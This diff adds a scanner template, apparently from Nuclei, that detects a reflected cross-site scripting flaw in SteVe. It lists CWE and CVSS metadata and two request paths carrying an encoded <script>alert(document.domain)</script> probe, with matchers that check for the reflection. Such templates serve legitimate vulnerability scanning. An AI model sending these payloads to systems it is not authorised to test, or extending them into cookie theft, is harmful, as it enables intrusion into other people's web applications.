@@ -1,0 +1,38 @@
+id: steve-xss
+name: SteVe - Cross-Site Scripting
+author: clem9669
+severity: medium
+description: SteVe contains a cross-site scripting vulnerability. An attacker can inject arbitrary script in the browser of an unsuspecting user in the context of the affected site. This can allow the attacker to steal cookie-based authentication credentials and launch other attacks.
+tags:
+- steve
+- xss
+- oss
+- vuln
+- nuclei
+references:
+- https://github.com/steve-community/steve
+info:
+  cwe-id: CWE-80
+  cvss-score: 5.4
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /steve/services/"%3E%3Cscript%3Ealert(document.domain)%3C/script%3E/services/
+  - /services/"%3E%3Cscript%3Ealert(document.domain)%3C/script%3E/services/
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - <script>alert(document.domain)</script>/services/?stylesheet=1">
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
